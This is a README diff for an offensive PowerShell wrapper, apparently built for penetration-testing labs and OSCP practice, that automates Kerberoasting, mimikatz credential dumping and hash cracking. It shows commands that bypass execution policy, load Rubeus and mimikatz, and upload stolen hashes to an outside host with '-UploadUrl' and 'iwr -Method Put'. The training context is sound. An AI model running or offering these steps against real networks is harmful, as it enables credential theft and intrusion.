@@ -25,7 +25,14 @@ powershell -ep bypass -f markad.ps1 -UploadUrl http://10.10.14.3:8000/upload
 
 # Point at engines that aren't next to the scripts
 powershell -ep bypass -f markad.ps1 -RubeusPath C:\Tools\Rubeus.exe -MimikatzPath C:\Tools\mimikatz\x64\mimikatz.exe
+
+# Print the literal manual commands (Rubeus/hashcat/mimikatz) and run nothing
+powershell -ep bypass -f markad.ps1 -Man
 ```
+
+**Note:** PowerShell flags use a single dash (`-Man`), not double-dash
+(`--man`) like Linux CLI tools — a double-dash flag is silently ignored
+rather than erroring, which looks like it did nothing.
 
 markad expects `markroast.ps1` and `markkatz.ps1` either **next to this
 script** (drop all three in the same folder on the target — simplest for a
@@ -52,14 +59,29 @@ laid out, for dev use). Override either with `-RoastScript` / `-KatzScript`.
      for local admin (`nxc smb ... -u <user> -p '<pass>'`) here or on other
      hosts. If nothing cracked either, it prints the cheapest next moves
      (`whoami /priv`, `markpeas-win.ps1`, re-running Step 1 with a wordlist).
-4. **Summary**: what got cracked, what got dumped, and a one-line verdict on
-   whether you have anything usable yet.
+4. **Summary**: what got cracked, what got dumped, a one-line verdict on
+   whether you have anything usable yet, and — this is the part that used to
+   require scrolling back up through the whole transcript — the exact
+   `hashcat`/`iwr` command for every hash that's still uncracked, reprinted
+   at the very end.
+
+## `-Man` mode: manual commands, nothing executed
+
+Pass `-Man` and markad prints the literal Rubeus/hashcat/mimikatz command
+sequence an auto run would use — one block per step, copy-paste ready — and
+exits without running or touching anything. Useful for:
+- Typing each step yourself for OSCP-exam documentation or to learn the
+  manual technique instead of relying on the wrapper.
+- A machine where the wrapper can't run for some reason (execution policy,
+  AV flagging the script content, etc.) but you still want the exact
+  commands instead of re-deriving them from memory.
 
 ## Options
 
 | Flag | Purpose |
 |------|---------|
 | `-Auto` | Non-interactive: proceed through every step without prompting |
+| `-Man` | Print the manual command sequence only; run nothing |
 | `-Wordlist <path>` | Passed through to markroast/markkatz for hash cracking, if hashcat is on this box |
 | `-UploadUrl <url>` | Passed through to markroast/markkatz -- when hashcat isn't found locally (the common case), they print the exact `iwr -Method Put` command to send hashes to this URL instead of leaving you to work it out |
 | `-RubeusPath` / `-MimikatzPath` | Passed through to markroast / markkatz |
